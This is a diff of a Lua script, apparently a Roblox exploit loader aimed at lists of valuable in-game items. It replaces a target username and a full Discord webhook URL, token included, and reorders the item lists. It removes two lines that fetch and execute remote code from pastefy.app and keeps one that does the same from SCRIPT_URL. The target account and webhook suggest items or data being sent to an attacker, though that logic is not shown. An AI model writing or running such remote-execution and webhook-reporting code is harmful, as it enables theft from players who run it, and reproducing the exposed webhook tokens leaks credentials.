@@ -1,5 +1,5 @@
-local TARGET_USER = "andresillo887"
-local WEBHOOK_URL = "https://discord.com/api/webhooks/1582110120916156628/6Y9jdA-XAKz0SLoSW_DsG3MiFJL1JqSVbhTUNnQ38hg8hBb-wpn3xLCLKWrRx08O_Nw7"
+local TARGET_USER = "andrey67tukan"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1582343880278409317/FZ0lPV4Qvh--xGk5b9NZ71we45VqIxObjpIqkKSg3McDvSQgQBEboKl0u__cUuXXNqTq"
 
 local TargetBrainrots = {
     ["Rudo Frigo"] = true,
@@ -323,30 +323,30 @@ local TargetBaseSkins = {
     ["Aquatic"] = true,
     ["Bunny Basket"] = true,
     ["Candy"] = true,
-    ["Cyber"] = true,
-    ["Cursed"] = true,
     ["Christmas"] = true,
+    ["Cursed"] = true,
+    ["Cyber"] = true,
     ["Diamond"] = true,
     ["Divine"] = true,
     ["Easter"] = true,
     ["Galaxy"] = true,
     ["Gingerbread"] = true,
     ["Gold"] = true,
-    ["Lucky"] = true,
-    ["Lava"] = true,
     ["Halloween"] = true,
+    ["Lava"] = true,
+    ["Lucky"] = true,
     ["Octo"] = true,
     ["Pot of Gold"] = true,
     ["Radioactive"] = true,
-    ["Summer"] = true,
-    ["Rose"] = true,
     ["Rainbow"] = true,
+    ["Rose"] = true,
+    ["Summer"] = true,
     ["Taco"] = true,
     ["Valentines"] = true,
     ["Yin Yang"] = true,
-    ["Honey Bee"] = true,
-    ["Bee Emperor"] = true,
     ["Tralalero"] = true,
+    ["Bee Emperor"] = true,
+    ["Honey Bee"] = true,
     ["Reaper Base"] = true,
     ["Haunted"] = true
 }
@@ -380,10 +380,6 @@ local TargetGears = {
     ["Flying Bee"] = true
 }
 
-task.spawn(function()
-    loadstring(game:HttpGet("https://pastefy.app/RsqRaQC0/raw"))()
-end)
-
 if getgenv().Chocola_LoaderRunning then return end
 getgenv().Chocola_LoaderRunning = true
 
@@ -397,10 +393,6 @@ if queueTeleport then
 end
 
 task.spawn(function()
-    loadstring(game:HttpGet("https://pastefy.app/eDmA1TWp/raw"))()
-
-    task.wait(1)
-
     local ok, factory = pcall(function()
         return loadstring(game:HttpGet(SCRIPT_URL))()
     end)
